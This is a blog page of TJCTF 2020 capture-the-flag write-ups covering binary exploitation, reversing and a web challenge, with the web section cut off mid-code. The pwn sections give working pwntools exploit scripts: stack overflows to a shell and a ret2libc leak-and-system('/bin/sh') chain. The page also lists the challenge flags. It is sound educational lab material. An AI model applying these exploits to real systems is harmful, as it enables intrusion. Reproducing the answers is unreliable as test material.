@@ -1,0 +1,678 @@
+<!DOCTYPE html>
+<html lang="en-US">
+  <head>
+
+    <!-- Favicon -->
+    <link rel="icon" href="/favicon.ico" type="image/x-icon" />
+    <!-- Global site tag (gtag.js) - Google Analytics -->
+    <script async src="https://www.googletagmanager.com/gtag/js?id=UA-125438475-1"></script>
+    <script>
+      window.dataLayer = window.dataLayer || [];
+      function gtag(){dataLayer.push(arguments);}
+      gtag('js', new Date());
+
+      gtag('config', 'UA-125438475-1');
+    </script>
+
+    <meta charset='utf-8'>
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <link rel="stylesheet" href="/assets/css/style.css?v=bcbe59b97443d4208e1bb616f78a25aac6de24cf">
+
+    
+      <meta property="og:image:secure_url" content="http://localhost:4000/images/CTF/TJCTF2020/logo.png" />
+    
+
+<!-- Begin Jekyll SEO tag v2.5.0 -->
+<title>TJCTF 2020 | RazviOverflow</title>
+<meta name="generator" content="Jekyll v3.7.3" />
+<meta property="og:title" content="TJCTF 2020" />
+<meta name="author" content="Razvi" />
+<meta property="og:locale" content="en_US" />
+<meta name="description" content="TJCTF 2020 challenge writeups." />
+<meta property="og:description" content="TJCTF 2020 challenge writeups." />
+<link rel="canonical" href="http://localhost:4000/ctfwriteups/TJCTF2020/" />
+<meta property="og:url" content="http://localhost:4000/ctfwriteups/TJCTF2020/" />
+<meta property="og:site_name" content="RazviOverflow" />
+<meta property="og:image" content="http://localhost:4000/images/CTF/TJCTF2020/logo.png" />
+<meta property="og:type" content="article" />
+<meta property="article:published_time" content="2020-05-27T00:00:00+02:00" />
+<script type="application/ld+json">
+{"description":"TJCTF 2020 challenge writeups.","author":{"@type":"Person","name":"Razvi"},"@type":"BlogPosting","url":"http://localhost:4000/ctfwriteups/TJCTF2020/","image":"http://localhost:4000/images/CTF/TJCTF2020/logo.png","headline":"TJCTF 2020","dateModified":"2020-05-27T00:00:00+02:00","datePublished":"2020-05-27T00:00:00+02:00","mainEntityOfPage":{"@type":"WebPage","@id":"http://localhost:4000/ctfwriteups/TJCTF2020/"},"@context":"http://schema.org"}</script>
+<!-- End Jekyll SEO tag -->
+
+
+  </head>
+
+  <body>
+
+    <header style="padding-top: 10px; padding-bottom: 10px; margin-bottom: 10px;">
+      <div class="container">
+        <h1>RazviOverflow</h1>
+        <h2 style="color: #666;">Exploit code, not people.</h2>
+
+        <section id="downloads">
+          
+          <a href="/" class="btn btn-root-page"><span class="icon"></span>Root page</a>
+          <a href="https://twitter.com/razvieu?lang=en" class="btn btn-twitter"><span class="icon"></span>Twitter</a>
+          <a href="http://github.com/RazviOverflow/razvioverflow.github.io" class="btn btn-github"><span class="icon"></span>View on GitHub</a>
+        </section>
+      </div>
+    </header>
+
+    <div class="container">
+
+      
+
+      <section id="title" style="margin-bottom: 0px;">
+        <h1 style="font-size: 30px; margin-bottom: 0px;">TJCTF 2020</h1>
+        
+          <date style="font-size: 13px; color: #666;">Posted on 27 May 2020. 
+              <!-- 
+              
+              
+                Last modified on .
+               -->
+          </date>
+        
+      </section>
+
+      
+      <section id="tags">
+          <span>
+                
+                  
+                  <a href="/tags/ctf"><nobr>ctf</nobr></a>
+                
+                  
+                  <a href="/tags/writeup"><nobr>writeup</nobr></a>
+                
+                  
+                  <a href="/tags/tjctf"><nobr>tjctf</nobr></a>
+                
+          </span>
+      </section>
+      
+      <section align="justify" id="main_content">
+        <p align="center">
+  <img src="/images/CTF/TJCTF2020/logo.png" />
+</p>
+
+<p>Main CTF page: <a href="https://tjctf.org/">https://tjctf.org/</a><br />
+CTFTime even page: <a href="https://ctftime.org/event/928">https://ctftime.org/event/928</a><br />
+Thomas Jefferson Computer Securit Club (TJCSC): <a href="https://activities.tjhsst.edu/csc/">https://activities.tjhsst.edu/csc/</a></p>
+
+<p>TJCTF2020 was a CTF organized by the Computer Security Club from the Thomas Jefferson High School for Science and Technology. It was a very nice CTF well suited for beginners and mid-experienced players. There was a wide variety of challenges and they were pretty fun <em>(although some involved guessing :P)</em>. Their difficulty was well balanced ranging from easy to medium and they were aimed at people that, just like me, are learning the very foundations. As always, the main objective is learning and we achieved it :).</p>
+
+<p>Just like the last time, I participated along with <a href="https://twitter.com/ManuSanchez54">Kashmir54</a> and <a href="https://twitter.com/daniel_uroz">urzu</a> and we ended up in 149-147th position. It’s a pretty good result given the lack of time the 3 of us had. I’d like to thank both of them :)</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/scoreboard0.png" />
+  <img src="/images/CTF/TJCTF2020/scoreboard1.png" />
+</p>
+
+<p>The CTF had several categories. In this page you will find the writeups for some of the challenges we solved:</p>
+<ul>
+  <li>Pwn / Binary Exploitation:
+    <ul>
+      <li>Seashells, Tinder and OSRS.</li>
+    </ul>
+  </li>
+  <li>Reverse Engineering:
+    <ul>
+      <li>Gym and ASMR.</li>
+    </ul>
+  </li>
+  <li>Web:
+    <ul>
+      <li>Login, Sarah Palin Fanpage and Login Sequel.</li>
+    </ul>
+  </li>
+  <li>Crypto:
+    <ul>
+      <li>Tap Dancing and Titanic.</li>
+    </ul>
+  </li>
+</ul>
+
+<h1 id="binary-exploitation">Binary Exploitation</h1>
+<h2 id="seashells">Seashells</h2>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/seashells0.png" />
+</p>
+
+<p>In this challenge we’re given an executable ELF64 file. I decompiled it with <a href="https://github.com/radareorg/cutter">Cutter</a>, the radare2 graphical interface. The first thing to always check is the protections of the binary.</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/seashells1.png" />
+</p>
+
+<p>As we can see, it’s not a Position-Indepent Code (pic) binary and it has no canaries, only the NX bit is activated. Looking at the main code, we can easily identify the vulnerable <code class="highlighter-rouge">gets</code> call. The buffer used is 0xa (10) bytes long and we will need 8 padding bytes for the saved RBP (we’re on 64 bits, registers are 64bits).</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/seashells2.png" />
+</p>
+
+<p>This means we can overwrite the return address of the function from which <code class="highlighter-rouge">gets</code> is called. Now, how do we want to hijack the program execution flow? We must find some place of interest for us to jump to. <code class="highlighter-rouge">main</code> function has nothing interesting for us. However, if we take a look at the declared binary’s functions:</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/seashells3.png" />
+</p>
+
+<p>We spot a function called <code class="highlighter-rouge">shell</code>.</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/seashells4.png" />
+</p>
+
+<p>Taking a look at it’s code we can see it simply checks if a given position in memory is equal to <code class="highlighter-rouge">0xdeadcafebabebeef</code> and, if it is, it calls <code class="highlighter-rouge">system(/bin/sh)</code>.</p>
+
+<p>Obviously, the objective is to spawn the shell. There are two possible solutions for this challenge, one easier than the other:</p>
+<ul>
+  <li>Since we can overwrite <code class="highlighter-rouge">main</code>’s’ return address and the binary isn’t PIC, we can jump directly to pushing “/bin/sh” into the stack and calling <code class="highlighter-rouge">system()</code> <em>(blue arrow in the image above)</em>.</li>
+  <li>Since the comparison is made via <code class="highlighter-rouge">rdi</code> register, we could look for a ROP gadget that performs: <code class="highlighter-rouge">pop rdi; ret;</code>, jump to it and place the value on the stack so it passes the comparison.</li>
+</ul>
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/seashells5.png" /><br />
+  There indeed exists the needed ROP gadget.
+</p>
+
+<p>The first solution is obviously easier. However, in the following script I included both solutions (ROP is commented).</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c"># RazviOverflow </span>
+<span class="c"># Python3</span>
+<span class="kn">from</span> <span class="nn">pwn</span> <span class="kn">import</span> <span class="o">*</span>
+
+<span class="c">#binary = process("seashells")</span>
+<span class="n">binary</span> <span class="o">=</span> <span class="n">remote</span><span class="p">(</span><span class="s">"p1.tjctf.org"</span><span class="p">,</span> <span class="mi">8009</span><span class="p">)</span>
+
+<span class="n">shell_function_address</span> <span class="o">=</span> <span class="mh">0x4006c7</span>
+<span class="c">#pop_rdi = 0x400803</span>
+<span class="n">str_bin_sh</span> <span class="o">=</span> <span class="mh">0x004006e3</span>
+
+<span class="k">print</span><span class="p">(</span><span class="n">binary</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="n">b</span><span class="s">"?"</span><span class="p">))</span>
+
+<span class="c">#payload = b"A" * 0xa + b"b" * 8 + p64(pop_rdi) + p64(0xdeadcafebabebeef) + p64(shell_function_address)</span>
+<span class="n">payload</span> <span class="o">=</span> <span class="n">b</span><span class="s">"A"</span> <span class="o">*</span> <span class="mh">0xa</span> <span class="o">+</span> <span class="n">b</span><span class="s">"b"</span> <span class="o">*</span> <span class="mi">8</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">str_bin_sh</span><span class="p">)</span> 
+
+<span class="n">binary</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span>
+<span class="c">#print(binary.recvall())</span>
+<span class="n">binary</span><span class="o">.</span><span class="n">interactive</span><span class="p">()</span>
+</code></pre></div></div>
+
+<p>Executing the script spawns a shell on the server and we can get the flag.</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/seashells6.png" />
+</p>
+
+<p>The flag is: tjctf{she_s3lls_se4_sh3ll5}</p>
+
+<h2 id="tinder">Tinder</h2>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/tinder0.png" />
+</p>
+
+<p>This time we have a ELF32 executable. When executing the binary, we are asked to provide certain information like the name or the bio and the program suddenly stops. This time I used IDA to disassemble it.</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/tinder1.png" />
+</p>
+
+<p>There are 4 consecutive calls to <code class="highlighter-rouge">input</code> function. Understanding <code class="highlighter-rouge">input</code> function is very easy, it’s just a wrapper for <code class="highlighter-rouge">fgets</code> that performs a couple of checks. Continuing with the <code class="highlighter-rouge">main</code> function, we can see that, in order to get the flag, the value stored at memory address [ebp+match]\ ([ebp-0Ch]) must be equal to 0xC0D3D00D.</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/tinder2.png" /><br />
+  <img src="/images/CTF/TJCTF2020/tinder3.png" />
+</p>
+
+<p><code class="highlighter-rouge">input</code> function has a first parameter that indicates the length of the bytes that <code class="highlighter-rouge">fgets</code> will read from the STDIN.</p>
+
+<p>In order to understand the overall logic of the program, I used the decompiler (pseudocode) from IDA since it is easier to understand. We can see <code class="highlighter-rouge">main</code> calls input passing a floating number:</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/tinder5.png" />
+</p>
+
+<p>And <code class="highlighter-rouge">input</code> uses it as a parameter for <code class="highlighter-rouge">fgets</code> (multiplying it by 16):</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/tinder6.png" />
+</p>
+
+<p>This means that everytime the user is requested for <code class="highlighter-rouge">input</code>, <code class="highlighter-rouge">fgets</code> reads up to 16 characters, except for the bio. The bio reads up to 16*8 (128) characters.</p>
+
+<p>It is now as simple as knowing the address or offset where the program starts writing the user-provided bio and the address or offset where the check will be performed.</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/tinder8.png" />
+</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/tinder7.png" />
+</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/tinder9.png" />
+</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/tinder10.png" />
+</p>
+
+<p>bio user input starts at address ebp - 0x80 while check is performed at address ebp - 0xc.</p>
+
+<p>Since bio is at a lower address than check and the distance between the both positions is 116 (128 (0x80) - 12 (0xc)), we can reach and overwrite check. Please bear in mind we can write as much as 128 bytes, so writing 116 and then 0xC0D3D00D (which is 4 bytes long) is totally possible.  Remember that writing in memory always happens upwards (toward higher memory addresses). This is how the stack layout looks like:</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/tinder11.png" />
+</p>
+
+<p>So the payload, when asked about the bio, will be “A” * 116 + \x0D\xD0\xD3\xC0.</p>
+
+<p>Implementing it with pwntools is fairly simple.</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c"># RazviOverflow</span>
+<span class="c"># Python3</span>
+<span class="kn">from</span> <span class="nn">pwn</span> <span class="kn">import</span> <span class="o">*</span>
+
+<span class="n">payload</span> <span class="o">=</span> <span class="n">b</span><span class="s">"A"</span> <span class="o">*</span> <span class="mi">116</span> <span class="o">+</span> <span class="n">p32</span><span class="p">(</span><span class="mh">0xC0D3D00D</span><span class="p">)</span>
+<span class="n">filling</span> <span class="o">=</span> <span class="n">b</span><span class="s">"Razvi"</span>
+
+<span class="c">#binary = process("Tinder")</span>
+<span class="n">binary</span> <span class="o">=</span> <span class="n">remote</span><span class="p">(</span><span class="s">"p1.tjctf.org"</span><span class="p">,</span> <span class="mi">8002</span><span class="p">)</span>
+
+<span class="k">print</span><span class="p">(</span><span class="n">binary</span><span class="o">.</span><span class="n">recv</span><span class="p">())</span>
+<span class="n">binary</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="n">filling</span><span class="p">)</span>
+<span class="k">print</span><span class="p">(</span><span class="n">binary</span><span class="o">.</span><span class="n">recv</span><span class="p">())</span>
+<span class="n">binary</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="n">filling</span><span class="p">)</span>
+<span class="k">print</span><span class="p">(</span><span class="n">binary</span><span class="o">.</span><span class="n">recv</span><span class="p">())</span>
+<span class="n">binary</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="n">filling</span><span class="p">)</span>
+<span class="k">print</span><span class="p">(</span><span class="n">binary</span><span class="o">.</span><span class="n">recv</span><span class="p">())</span>
+<span class="n">binary</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span>
+<span class="k">print</span><span class="p">(</span><span class="n">binary</span><span class="o">.</span><span class="n">recvall</span><span class="p">())</span>
+</code></pre></div></div>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/tinder12.png" />
+</p>
+
+<p>Flag is: tjctf{0v3rfl0w_0f_m4tch35}</p>
+
+<h2 id="osrs-old-school-runescape">OSRS (Old School RuneScape)</h2>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/osrs00.png" />
+</p>
+
+<p>The binary to exploit this time has no protections at all. No PIC, no N^X bit and no canaries.</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/osrs01.png" />
+</p>
+
+<p>When executing it, it asks about some tree type. Dependin on the provided input, the binary either prints a number (an address) or print a brief description.</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/osrs02.png" />
+</p>
+
+<p>At a first glance the binary doesn’t look too complicated. <code class="highlighter-rouge">main</code> function calls <code class="highlighter-rouge">get_tree</code> in order to get the input of the user.</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/osrs03.png" />
+</p>
+
+<p>And <code class="highlighter-rouge">get_tree</code> performs a vulnerable call (<code class="highlighter-rouge">gets</code>). This means we can overwrite addresses in memory.</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/osrs04.png" />
+</p>
+
+<p>After the user inserts the input, it is checked to see whether it equals to some entry of the <em>trees</em> array. We don’t really care what values are stored in <em>trees</em>. The interesting thing here is that whenever the user inputs a value that’s not in the <em>trees</em> array, the program prints the message <em>I don’t have the tree %d</em>. Since the format string has the format specifier %d, it will interpret the parameter as an integer. That is, it will print the base address of [ebp+s], aka the user input. Please notice how <code class="highlighter-rouge">gets</code> writes to [ebp+s].</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/osrs05.png" />
+</p>
+
+<p>The intended solution, as I understand it, is to take advantage of the buffer’s stack address that’s being leaked. These are the steps to exploit it:</p>
+<ul>
+  <li>Execute the program inserting some padding and overwrite <code class="highlighter-rouge">get_tree</code>’s return address with the address of <code class="highlighter-rouge">get_tree</code> so it gets executed again and not return back to main.</li>
+  <li>You are now in the second iteration of the program so given the address that has just been leaked (that’s where the input will be), insert shellcode + padding and overwrite <code class="highlighter-rouge">get_tree</code>’s return address with the address leaked.</li>
+  <li>This way you leak the address of the input on the stack, execute the vulnerable function again, insert the shellcode and jump to it. The leak is necessary since the server has ASLR activated (we know this because stack, amongst other memory regions, are randomized). Bear in mind that overwriting <code class="highlighter-rouge">get_tree</code>’s return address with its own address allows us to basically have infinite iterations of the vulnerable call.</li>
+</ul>
+
+<p>You can find writeups about the intended solution <a href="https://ctftime.org/writeup/20754">here</a> and <a href="https://ctftime.org/writeup/20727">here</a>.</p>
+
+<p>The solution I implemented is not the intended and I feel like it is somewhat an overkill for this challenge. However, it’s a solution that works with this and harder challenges :)</p>
+
+<p>My solution is a ret2libc attack. I performed it leaking the version of libc used in the server by printing the addresses of several dynamically loaded functions and then, using the corresponding offsets, calling system(/bin/sh) to get a shell.</p>
+
+<p>Here’s the script:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c"># RazviOverflow</span>
+<span class="c"># Python3</span>
+
+<span class="kn">from</span> <span class="nn">pwn</span> <span class="kn">import</span> <span class="o">*</span>
+
+<span class="n">binary</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s">"./binary"</span><span class="p">)</span>
+
+<span class="c">#print(binary.symbols)</span>
+
+<span class="n">got_puts</span> <span class="o">=</span> <span class="n">p32</span><span class="p">(</span><span class="n">binary</span><span class="o">.</span><span class="n">got</span><span class="p">[</span><span class="n">b</span><span class="s">"puts"</span><span class="p">])</span>
+<span class="c">#got_gets = binary.got[b"gets"]</span>
+<span class="c">#got_libc_start_main = binary.got[b"__libc_start_main"]</span>
+<span class="n">got_setbuf</span> <span class="o">=</span> <span class="n">p32</span><span class="p">(</span><span class="n">binary</span><span class="o">.</span><span class="n">got</span><span class="p">[</span><span class="n">b</span><span class="s">"setbuf"</span><span class="p">])</span>
+<span class="n">got_strcasecmp</span> <span class="o">=</span> <span class="n">p32</span><span class="p">(</span><span class="n">binary</span><span class="o">.</span><span class="n">got</span><span class="p">[</span><span class="n">b</span><span class="s">"strcasecmp"</span><span class="p">])</span>
+
+<span class="n">plt_puts</span> <span class="o">=</span> <span class="n">p32</span><span class="p">(</span><span class="n">binary</span><span class="o">.</span><span class="n">plt</span><span class="p">[</span><span class="n">b</span><span class="s">"puts"</span><span class="p">])</span>
+<span class="c">#plt_gets = binary.plt[b"gets"]</span>
+<span class="c">#plt_libc_start_main = binary.plt[b"__libc_start_main"]</span>
+<span class="c">#plt_setbuf = binary.plt[b"setbuf"]</span>
+<span class="c">#plt_strcasecmp = binary.plt[b"strcasecmp"]</span>
+<span class="n">get_tree_addr</span> <span class="o">=</span> <span class="n">p32</span><span class="p">(</span><span class="n">binary</span><span class="o">.</span><span class="n">symbols</span><span class="p">[</span><span class="n">b</span><span class="s">"get_tree"</span><span class="p">])</span>
+
+<span class="c">#binary = process("binary")</span>
+<span class="s">'''
+0x08049e74      .dword 0xf7dd3480  ; RELOC 32 setbuf        
+0x08049e78      .dword 0x080483d6  ; RELOC 32 printf        
+0x08049e7c      .dword 0xf7dcbb00  ; RELOC 32 gets          trailing null byte. Won't get printed by puts.
+0x08049e80      .dword 0xf7dcc550  ; RELOC 32 puts
+0x08049e84      .dword 0xf7d7be00  ; RELOC 32 __libc_start_main   trailing null byte. Won't get printed by puts.
+0x08049e88      .dword 0xf7ebcea0  ; RELOC 32 strcasecmp
+'''</span>
+
+<span class="c"># Buffer is at ebp - 0x10c </span>
+<span class="n">padding</span> <span class="o">=</span> <span class="n">b</span><span class="s">"A"</span> <span class="o">*</span> <span class="mh">0x10c</span>
+<span class="n">padding</span> <span class="o">+=</span> <span class="n">b</span><span class="s">"B"</span> <span class="o">*</span> <span class="mi">4</span> <span class="c"># saved_ebp or old_ebp, whatever you want to call it</span>
+
+<span class="n">ret_addr</span> <span class="o">=</span> <span class="n">get_tree_addr</span>
+
+<span class="n">payload_puts</span> <span class="o">=</span> <span class="n">padding</span> <span class="o">+</span> <span class="n">plt_puts</span> <span class="o">+</span> <span class="n">ret_addr</span> <span class="o">+</span> <span class="n">got_puts</span>
+<span class="n">payload_setbuf</span> <span class="o">=</span> <span class="n">padding</span> <span class="o">+</span> <span class="n">plt_puts</span> <span class="o">+</span> <span class="n">ret_addr</span> <span class="o">+</span> <span class="n">got_setbuf</span>
+<span class="n">payload_strcasecmp</span> <span class="o">=</span> <span class="n">padding</span> <span class="o">+</span> <span class="n">plt_puts</span> <span class="o">+</span> <span class="n">ret_addr</span> <span class="o">+</span> <span class="n">got_strcasecmp</span>
+
+
+<span class="c">#binary = process("./binary")</span>
+<span class="n">binary</span> <span class="o">=</span> <span class="n">remote</span><span class="p">(</span><span class="s">"p1.tjctf.org"</span><span class="p">,</span> <span class="mi">8006</span><span class="p">)</span>
+
+<span class="k">print</span><span class="p">(</span><span class="n">binary</span><span class="o">.</span><span class="n">recvline</span><span class="p">())</span> <span class="c"># Enter a tree type </span>
+<span class="n">binary</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="n">payload_puts</span><span class="p">)</span>
+<span class="n">binary</span><span class="o">.</span><span class="n">recvline</span><span class="p">()</span> <span class="c"># I dont have the tree</span>
+<span class="n">puts_address</span> <span class="o">=</span> <span class="n">binary</span><span class="o">.</span><span class="n">recvline</span><span class="p">()[:</span><span class="mi">4</span><span class="p">]</span>
+<span class="k">print</span><span class="p">(</span><span class="s">"Address of dynamically linked puts -&gt; "</span> <span class="o">+</span> <span class="nb">str</span><span class="p">(</span><span class="nb">hex</span><span class="p">(</span><span class="n">u32</span><span class="p">(</span><span class="n">puts_address</span><span class="p">))))</span>
+<span class="k">print</span><span class="p">(</span><span class="n">binary</span><span class="o">.</span><span class="n">recvline</span><span class="p">())</span> <span class="c"># Enter a tree type</span>
+<span class="n">binary</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="n">payload_setbuf</span><span class="p">)</span>
+<span class="n">binary</span><span class="o">.</span><span class="n">recvline</span><span class="p">()</span> <span class="c"># I dont have the tree</span>
+<span class="n">setbuf_address</span> <span class="o">=</span> <span class="n">binary</span><span class="o">.</span><span class="n">recvline</span><span class="p">()[:</span><span class="mi">4</span><span class="p">]</span>
+<span class="k">print</span><span class="p">(</span><span class="s">"Address of dynamically linked setbuf -&gt; "</span> <span class="o">+</span> <span class="nb">str</span><span class="p">(</span><span class="nb">hex</span><span class="p">(</span><span class="n">u32</span><span class="p">(</span><span class="n">setbuf_address</span><span class="p">))))</span>
+<span class="k">print</span><span class="p">(</span><span class="n">binary</span><span class="o">.</span><span class="n">recvline</span><span class="p">())</span> <span class="c"># Enter a tree type</span>
+<span class="n">binary</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="n">payload_strcasecmp</span><span class="p">)</span>
+<span class="n">binary</span><span class="o">.</span><span class="n">recvline</span><span class="p">()</span> <span class="c"># I dont have the tree</span>
+<span class="n">strcasecmp_address</span> <span class="o">=</span> <span class="n">binary</span><span class="o">.</span><span class="n">recvline</span><span class="p">()[:</span><span class="mi">4</span><span class="p">]</span>
+<span class="k">print</span><span class="p">(</span><span class="s">"Address of dynamically linked sstrcasecmp -&gt; "</span> <span class="o">+</span> <span class="nb">str</span><span class="p">(</span><span class="nb">hex</span><span class="p">(</span><span class="n">u32</span><span class="p">(</span><span class="n">strcasecmp_address</span><span class="p">))))</span>
+<span class="k">print</span><span class="p">(</span><span class="n">binary</span><span class="o">.</span><span class="n">recvline</span><span class="p">())</span> <span class="c"># Enter a tree type</span>
+
+
+<span class="s">'''
+On the first run I got:
+Address of dynamically linked puts -&gt; 0xf7e5e360
+Address of dynamically linked setbuf -&gt; 0xf7e64f10
+Address of dynamically linked sstrcasecmp -&gt; 0xf7f4c5b0
+
+According to libc.nullbyte.cat, it corresponds to libc6-i386_2.27-3ubuntu1_amd64 
+I will be getting system and bin_sh_str offsets relative to puts address
+'''</span>
+
+<span class="n">system_address</span> <span class="o">=</span> <span class="n">p32</span><span class="p">(</span><span class="n">u32</span><span class="p">(</span><span class="n">puts_address</span><span class="p">)</span> <span class="o">-</span> <span class="mh">0x2a650</span><span class="p">)</span>
+<span class="n">str_bin_sh</span> <span class="o">=</span> <span class="n">p32</span><span class="p">(</span><span class="n">u32</span><span class="p">(</span><span class="n">puts_address</span><span class="p">)</span> <span class="o">+</span>    <span class="mh">0x11456f</span><span class="p">)</span>
+
+<span class="n">shell_payload</span> <span class="o">=</span> <span class="n">padding</span> <span class="o">+</span> <span class="n">system_address</span> <span class="o">+</span> <span class="n">b</span><span class="s">"AAAA"</span> <span class="o">+</span> <span class="n">str_bin_sh</span>
+
+<span class="n">binary</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="n">shell_payload</span><span class="p">)</span>
+<span class="n">binary</span><span class="o">.</span><span class="n">interactive</span><span class="p">()</span>
+
+<span class="c"># Flag is: tjctf{tr33_c0de_in_my_she115}</span>
+</code></pre></div></div>
+
+<p>Flag is: tjctf{tr33_c0de_in_my_she115}</p>
+
+<h1 id="reversing">Reversing</h1>
+<h2 id="gym">Gym</h2>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/gym0.png" />
+</p>
+
+<p>In this challenge we’re given a binary. Executing it asks the user to go from 211 to 180 lbs in 7 days, performing one action per day. The binary must be reversed so we can find how to reach 180.</p>
+
+<p>When reversing the binary, one can notice there are 4 functions that correspond to eating healthy, doing pushups, running and sleeping. You can select one of the each day and it will subtract from the total weight a fixed number of pounds:</p>
+<ul>
+  <li>[1] Eat healthy: -4</li>
+  <li>[2] Do pushup: -1 <em>(It doesn’t matter the text says do <strong>50</strong> pushups)</em></li>
+  <li>[3] Go run: -2</li>
+  <li>[4] Go sleep: -3</li>
+</ul>
+
+<p>If you try to reach 180 from 211 performing only 7 activities, you’ll notice it is not possible. The closer is 211 - (eat_healthy * 7) = 183.</p>
+
+<p>The trick can only be seen reversing the binary (hence the category of the challenge) and turns out every time the user goes to run it also sleeps. That is, every time you choose to [3] run (-2) you automatically sleep as well (-3) resulting in a total 5 pounds weight loss.</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/gym1.png" />
+</p>
+
+<p>This way, in order to reach 180 you must go running 6 times (-30) and then do pushups (-1).</p>
+
+<p>The flag is: tjctf{w3iGht_l055_i5_d1ff1CuLt}</p>
+
+<h1 id="asmr">ASMR</h1>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/asmr0.png" />
+</p>
+
+<p>This time we’re given a NASM file. In order to compile it to an ELF and then debug it, you must use the following commands:</p>
+
+<p><code class="highlighter-rouge">nasm -f elf64 file.asm</code>
+<code class="highlighter-rouge">ld -s -o program file.o</code></p>
+
+<p>After compiling it, we can see there are a lot of syscalls. Each syscall is identified by a given number, you can check them up in <a href="https://www.informatik.htw-dresden.de/~beck/ASM/syscall_list.html">this link</a> (there are many other resources, just google “linux systemcall list”).</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/asmr3.png" />
+</p>
+
+<p>Inspecting the code you will realize the binary opens a socket in a given port at localhost and expects a password. Debugging can reveal the logic applied to the input. That is, it is XORed with 0x69 and then checked whether it equals to the numbers pointed by the arrows in the image below.</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/asmr1.png" />
+</p>
+
+<p>So, in order to get the correct password for the binary we can simply apply XOR to those numbers. Please bear in mind the numbers are in little endian order and rbp-0x48 comes first, and then rbp-0x50. That is because writing happens from lower toward higher memory addresses.</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/asmr4.png" />
+</p>
+
+<p>The script can be as simple as:</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/asmr5.png" />
+</p>
+
+<p>Notice how I added a leading 0 in order to make the byte pairing correct. Keep in mind 0xc0c10361 is the same as 0x0c0c10361 but the latter has even number of digits and hence can be correctly splitted up in bytes.</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/asmr2.png" />
+</p>
+
+<h1 id="web">Web</h1>
+<h2 id="login">Login</h2>
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/login0.png" />
+</p>
+
+<p>This challenge consisted of a login panel that had an obfuscated JavaScript running.</p>
+
+<p align="center">
+  <img src="/images/CTF/TJCTF2020/login1.png" />
+</p>
+
+<p>Using one of many JS deobfuscators online we got the following code:</p>
+
+<div class="language-javascript highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kd">var</span> <span class="nx">array_strings</span><span class="o">=</span><span class="p">[</span><span class="s1">'value'</span><span class="p">,</span><span class="s1">'4312a7be33f09cc7ccd1d8a237265798'</span><span class="p">,</span><span class="s1">'Sorry.</span><span class="err">\</span><span class="s1">x20Wrong</span><span class="err">\</span><span class="s1">x20username</span><span class="err">\</span><span class="s1">x20or</span><span class="err">\</span><span class="s1">x20password.'</span><span class="p">,</span><span class="s1">'admin'</span><span class="p">,</span><span class="s1">'tjctf{'</span><span class="p">,</span><span class="s1">'getElementsByName'</span><span class="p">,</span><span class="s1">'toString'</span><span class="p">];</span>
+
+<span class="p">(</span><span class="kd">function</span><span class="p">(</span><span class="nx">data</span><span class="p">,</span> <span class="nx">_0x31ce84</span><span class="p">)</span> <span class="p">{</span>
+    <span class="kd">var</span> <span class="nx">_0x55c419</span> <span class="o">=</span> <span class="kd">function</span><span class="p">(</span><span class="nx">_0x56392e</span><span class="p">)</span> <span class="p">{</span>
+        <span class="k">while</span> <span class="p">(</span><span class="o">--</span><span class="nx">_0x56392e</span><span class="p">)</span> <span class="p">{</span>
